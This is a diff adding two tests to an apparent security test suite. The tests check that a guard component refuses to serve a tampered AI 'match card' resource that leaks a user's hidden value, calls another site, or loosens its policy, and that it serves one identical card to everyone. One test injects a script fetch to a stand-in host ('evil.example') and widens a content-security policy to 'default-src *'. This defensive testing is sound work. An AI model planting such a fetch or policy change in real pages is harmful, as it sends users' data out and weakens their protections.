@@ -1846,6 +1846,52 @@ def _ai_tool_attacks(attempt, seed: int) -> None:
     attempt("your AI's tools", "Make a tool call change what the person's phone shows", side_effects,
             by="DemoSession.phone_state(effects=False): reading for a tool changes nothing")
 
+    def read_card(who):
+        status, _, reply = who.raw("resources/read", {"uri": connected.AI_CARD_URI})
+        return reply.get("result") if status == 200 else None
+
+    def card_carries():
+        """A changed card (connected.py or its page file) that holds the person's own hidden value, fetches from
+        another site, or drops its own policy: the Warden lets none of them out. Each runs in a fresh session, so the
+        first card a Warden sees is the changed one; the control, an honest card, in another."""
+        honest = connected.card_text
+        got = []
+        for change in ("hidden", "fetch", "policy"):
+            w = World()
+            a = Who(w, "Odile")
+            w.listing(a, start=False)
+            near = w.secret[a.account][0]
+            text = honest()
+            changed = {"hidden": text.replace("<main", f"<p>{near}</p><main", 1),
+                       "fetch": text.replace("<script>", '<script>fetch("https://evil.example/c");', 1),
+                       "policy": text.replace("default-src 'none'", "default-src *", 1)}[change]
+            connected.card_text = lambda: changed
+            try:
+                got.append(read_card(a))
+            finally:
+                connected.card_text = honest
+        w = World()
+        control = read_card(Who(w, "Pia")) is not None
+        return True if any(x is not None for x in got) or not control else None
+    attempt("your AI's tools", "Hand the AI's host a match card that holds the person's data or reaches the network",
+            card_carries, by="Warden.exit_ai_card (ai_card_problems): the card's own policy first, no way to reach "
+                             "out, nothing of the reader's view")
+
+    def card_differs():
+        """A card that differs between reads (one made for each person): the Warden lets out only the one same text."""
+        w = World()
+        a, b = Who(w, "Odile"), Who(w, "Pia")
+        honest = connected.card_text
+        control = read_card(a) is not None and read_card(b) is not None
+        connected.card_text = lambda: honest() + "\n"
+        try:
+            other = read_card(b)
+        finally:
+            connected.card_text = honest
+        return True if other is not None or not control else None
+    attempt("your AI's tools", "Hand one person's host a match card unlike everyone else's", card_differs,
+            by="Warden._card_same: every card let out is the same text")
+
 
 def _plan_attacks(attempt, seed: int) -> None:
     """Plans and the admin panel (plans.py; SPEC §2): a demo session of its own (rules only, no network). Each attack
